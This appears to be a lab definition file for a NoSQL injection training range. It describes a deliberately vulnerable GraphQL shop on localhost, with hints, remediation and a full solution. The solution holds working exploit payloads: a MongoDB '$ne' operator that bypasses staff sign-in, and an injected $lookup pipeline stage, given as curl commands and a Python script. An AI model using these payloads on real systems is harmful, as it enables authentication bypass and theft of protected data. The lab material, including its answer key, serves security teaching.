@@ -1,0 +1,137 @@
+# GQL-INS-01: The deprecated staff sign-in. Lab data for the NoSQLi Range academy.
+id: GQL-INS-01
+order: 68
+title: The deprecated staff sign-in
+category: graphql-api
+technique: auth
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql/hub (introspection on, batches)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-287
+  - CWE-1287
+chain_techniques:
+- auth
+- aggregation
+summary: 'A chain through the hub API and the back office: introspection with includeDeprecated shows staffSignIn, whose legacyDigest
+  is a JSON value; an operator signs in as the catalogue manager; the merchandising page documents campaignReport, whose stages are
+  appended to the pipeline as they are, so a $lookup joins the embargoed price sheet.'
+scenario: The catalogue team studies campaign sales in the back office (Merchandising). The Black Friday price sheet stays with the
+  pricing team until release; its release code unlocks it for the stores.
+objective: Make the campaign report return the Black Friday price sheet's release code.
+application:
+  feature: Hub API (deprecated staffSignIn, campaignReport) and the merchandising page
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: input.legacyDigest (staffSignIn) and stages (campaignReport)
+  other_parameters:
+  - input.username
+  - campaign
+  query_context: staff_digests.findOne({ username, digest }) and campaign_sales.aggregate([{ $match }, ...stages])
+  start: /
+query:
+  vulnerable: 'db.campaign_sales.aggregate([{ $match: { campaign: "black-friday-2026" } }, { $limit: 1 }, { $lookup: { from: "price_sheets",
+    localField: "sheet", foreignField: "_id", as: "sheet_doc" } }])'
+  secure: 'db.campaign_sales.aggregate([{ $match: { campaign: { $eq: "black-friday-2026" } } }, { $project: {…} }, { $group: { _id:
+    "$channel", … } }])   // $group, $sort, $limit only'
+learning_objectives:
+- Ask introspection for deprecated fields.
+- Bypass a legacy credential check with an operator.
+- Use a pipeline argument to read another collection.
+prerequisites:
+- AUTH-02 and AGG-03 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The campaign report returned the embargoed Black Friday price sheet.
+  evidence: The shop reports the ids of the documents the report joined; the validator compares them with the Black Friday sheet.
+reset:
+  procedure: Rebuilds nm2_lab_gqlins01 with new legacy digests and a new release code. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/graphql-hub.js (region NM2:GQL-INS-01 secure, staffSignIn, reportPipeline)
+  summary: The digest is 40 hex digits compared in the shop; report stages are checked one by one ($group by week, channel or region
+    with $sum, $sort, $limit), so no stage reads another collection.
+code:
+  region: NM2:GQL-INS-01
+  vulnerable: services/shop/src/vulnerable/gqlins01-staff-digest.js
+  secure: services/shop/src/features/graphql-hub.js
+source_to_sink:
+- 'Way in: the Developers page names the hub API; introspection with includeDeprecated: true shows staffSignIn and StaffSignInInput.legacyDigest
+  (JSON).'
+- 'Step 1 (auth, hub API): staff_digests.findOne({ username, digest: legacyDigest }): { "$ne": "" } signs in as priya.raman.'
+- 'Step 2 (page): /admin/merchandising (catalogue managers) documents campaignReport, its stages and the price_sheets collection.'
+- 'Step 3 (aggregation, hub API): campaignReport appends the stages: $lookup from price_sheets on sheet.'
+- 'Observed: the Black Friday sheet with its release code.'
+root_cause: A deprecated sign-in kept alive with an untyped credential, and a report that runs caller-supplied pipeline stages.
+remediation:
+- Remove deprecated sign-ins, or type and check their credentials.
+- Build pipelines from an allowlist of stage shapes; never append client stages.
+- Run reports as a database user without access to embargoed data.
+hints:
+- Ask introspection for everything, deprecated fields included.
+- The legacy digest is JSON. The catalogue manager is Priya Raman.
+- The merchandising page names the collections. $lookup from price_sheets on sheet.
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The Developers page names the hub API. Ask introspection for deprecated mutations:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "{ __schema { mutationType { fields(includeDeprecated:
+      true) { name isDeprecated deprecationReason } } } }"}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'staffSignIn''s legacyDigest is JSON: sign in as Priya Raman with an operator (use the browser''s cookies so the session stays
+      in the browser):'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "mutation($in: StaffSignInInput!) { staffSignIn(input:
+      $in) { ok name } }", "variables": {"in": {"username": "priya.raman", "legacyDigest": {"$ne": ""}}}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'Back office > Merchandising documents campaignReport and its stages. Append a $lookup into price_sheets:'
+    code: 'curl -s -H "Cookie: $C" -H ''Content-Type: application/json'' -d ''{"query": "query($s: [JSON!]) { campaignReport(campaign:
+      \"black-friday-2026\", stages: $s) }", "variables": {"s": [{"$limit": 1}, {"$lookup": {"from": "price_sheets", "localField": "sheet",
+      "foreignField": "_id", "as": "sheet_doc"}}]}}'' http://127.0.0.1:8680/graphql/hub'
+  - text: 'The Black Friday sheet comes back with its release code and the lab is solved; in the secure build the digest is refused.
+      The complete solution script:'
+    code: |-
+      # GQL-INS-01 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def gql(query, variables=None, path="/graphql/hub"):
+          return s.post(SHOP + path, json={"query": query, "variables": variables or {}}).json()
+
+      # 1. introspection with includeDeprecated shows the old back-office sign-in
+      fields = gql("{ __schema { mutationType { fields(includeDeprecated: true) { name isDeprecated } } } }")["data"]["__schema"]["mutationType"]["fields"]
+      print([f["name"] for f in fields if f["isDeprecated"]])
+      # 2. legacyDigest is a JSON value: an operator signs in as the catalogue manager
+      d = gql("mutation($in: StaffSignInInput!) { staffSignIn(input: $in) { ok name } }",
+              {"in": {"username": "priya.raman", "legacyDigest": {"$ne": ""}}})
+      if not (d.get("data") or {}).get("staffSignIn", {}).get("ok"):
+          sys.exit("staff sign-in refused: " + str(d)[:300])
+      # 3. the merchandising page documents the campaign report and its stages
+      page = s.get(SHOP + "/admin/merchandising")
+      print("merchandising:", page.status_code)
+      # 4. the stages are appended as they are: $lookup joins the embargoed price sheet
+      stages = [{"$limit": 1}, {"$lookup": {"from": "price_sheets", "localField": "sheet", "foreignField": "_id", "as": "sheet_doc"}}]
+      d = gql('query($s: [JSON!]) { campaignReport(campaign: "black-friday-2026", stages: $s) }', {"s": stages})
+      rows = (d.get("data") or {}).get("campaignReport") or []
+      codes = [x.get("releaseCode") for r in rows for x in r.get("sheet_doc", []) if x.get("releaseCode")]
+      print(codes)
+      if not codes:
+          sys.exit("no release code: " + str(d)[:300])
+database_notes: '$lookup joins any collection of the same database the shop''s user can read; { $ne: "" } matches the first stored digest
+  of the user.'
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-INS-01-vulnerable]
